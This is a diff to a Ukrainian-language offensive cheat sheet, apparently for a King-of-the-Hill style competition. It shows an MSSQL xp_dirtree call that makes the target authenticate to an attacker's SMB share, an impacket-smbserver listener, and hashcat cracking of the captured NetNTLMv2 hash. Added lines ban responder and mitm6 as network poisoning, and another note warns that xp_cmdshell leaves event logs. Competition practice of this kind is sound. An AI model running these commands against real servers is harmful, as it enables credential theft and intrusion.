@@ -715,9 +715,14 @@ EXEC xp_dirtree '\\10.8.<G>.x\share', 1, 1;
 ```
 **Kali:**
 ```bash
-impacket-smbserver share ~/loot -smb2support          # або: responder -I tun0 -wv
+impacket-smbserver share ~/loot -smb2support
 hashcat -m 5600 netntlmv2.txt /usr/share/wordlists/rockyou.txt
 ```
+> ⚠ **бан (3.3):** `responder`/`mitm6`/`ntlmrelayx` тут **не використовувати**. Вони
+> отруюють спільну мережу (LLMNR/NBT-NS/mDNS) і збирають хеші **всіх трьох команд
+> і платформи**, а не лише цілі. Легальний варіант: `impacket-smbserver` — просто
+> слухає свій SMB на своїй Kali, поки **ціль** сама до нього звернеться
+> (`xp_dirtree`). Нічого не отруює.
 Отримали NetNTLMv2 сервісного акаунта → крек офлайн → акаунт **з `SeImpersonate`** → §1.
 
 > **Обережно з `xp_cmdshell`:** кожен виклик пише `4688`/`sysmon`, і `xp_cmdshell` бачать інші команди у `sys.dm_exec_requests`. Не роби через нього циклів «перевірити king.txt».
